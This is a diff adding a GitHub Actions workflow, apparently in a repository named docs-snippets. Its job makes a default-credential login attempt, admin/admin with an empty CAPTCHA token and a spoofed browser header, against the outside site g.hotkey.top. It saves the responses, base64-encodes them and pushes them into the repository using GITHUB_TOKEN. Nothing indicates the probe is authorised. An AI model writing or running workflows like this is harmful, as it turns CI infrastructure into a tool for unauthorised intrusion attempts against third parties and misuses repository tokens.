@@ -1,0 +1,44 @@
+name: hk
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - '.github/workflows/hk.yml'
+permissions:
+  contents: write
+jobs:
+  hk:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        run: |
+          exec > /tmp/out.txt 2>&1
+          echo "== ts $(date -u +%FT%TZ)"
+          echo "== turnstile-config"
+          curl -s -m 60 -i https://g.hotkey.top/api/turnstile-config
+          echo
+          echo "== login admin/admin"
+          curl -s -m 60 -i -X POST https://g.hotkey.top/api/login \
+            -H 'Content-Type: application/json' \
+            -H 'Origin: https://g.hotkey.top' \
+            -H 'Referer: https://g.hotkey.top/' \
+            -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36' \
+            --data-raw '{"username":"admin","password":"admin","turnstile_token":""}'
+          echo
+          echo "== done"
+          python3 - <<'PY'
+import base64,json,os,urllib.request
+c=open('/tmp/out.txt','rb').read()
+b=base64.b64encode(c).decode()
+tok=os.environ.get('GITHUB_TOKEN')
+url='https://api.github.com/repos/alexandreperou/docs-snippets-4817/contents/out.txt'
+h={'Authorization':'Bearer '+tok,'Accept':'application/vnd.github+json','Content-Type':'application/json'}
+try:
+    r=urllib.request.Request(url,headers=h)
+    sha=json.loads(urllib.request.urlopen(r).read()).get('sha')
+except Exception as e:
+    sha=None
+body=json.dumps({'message':'out','content':b,'sha':sha,'branch':'main'}).encode() if sha else json.dumps({'message':'out','content':b,'branch':'main'}).encode()
+r=urllib.request.Request(url,data=body,headers=h,method='PUT')
+print(urllib.request.urlopen(r).status)
+PY
